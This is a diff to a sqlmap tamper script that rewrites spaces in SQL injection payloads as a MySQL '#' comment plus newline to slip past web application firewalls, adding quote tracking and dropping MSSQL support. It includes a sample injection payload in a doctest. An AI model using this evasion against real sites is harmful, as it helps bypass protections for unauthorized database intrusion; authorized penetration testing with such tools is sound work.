@@ -1,7 +1,7 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2023 sqlmap developers (https://sqlmap.org/)
+Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
@@ -15,11 +15,12 @@ def tamper(payload, **kwargs):
     Replaces space character (' ') with a pound character ('#') followed by a new line ('\n')
 
     Requirement:
-        * MSSQL
         * MySQL
 
     Notes:
         * Useful to bypass several web application firewalls
+        * The '#' single-line comment used here is MySQL-only (despite this script's legacy name);
+          T-SQL has no '#' comment, so it does not apply to Microsoft SQL Server
 
     >>> tamper('1 AND 9227=9227')
     '1%23%0AAND%23%0A9227=9227'
@@ -28,12 +29,22 @@ def tamper(payload, **kwargs):
     retVal = ""
 
     if payload:
+        quote, doublequote = False, False
+
         for i in xrange(len(payload)):
-            if payload[i].isspace():
-                retVal += "%23%0A"
-            elif payload[i] == '#' or payload[i:i + 3] == '-- ':
-                retVal += payload[i:]
-                break
+            if payload[i] == '\'' and (i == 0 or payload[i - 1] != '\\'):
+                quote = not quote
+            elif payload[i] == '"' and (i == 0 or payload[i - 1] != '\\'):
+                doublequote = not doublequote
+
+            if not quote and not doublequote:
+                if payload[i].isspace():
+                    retVal += "%23%0A"
+                elif payload[i] == '#' or payload[i:i + 3] == '-- ':
+                    retVal += payload[i:]
+                    break
+                else:
+                    retVal += payload[i]
             else:
                 retVal += payload[i]
 
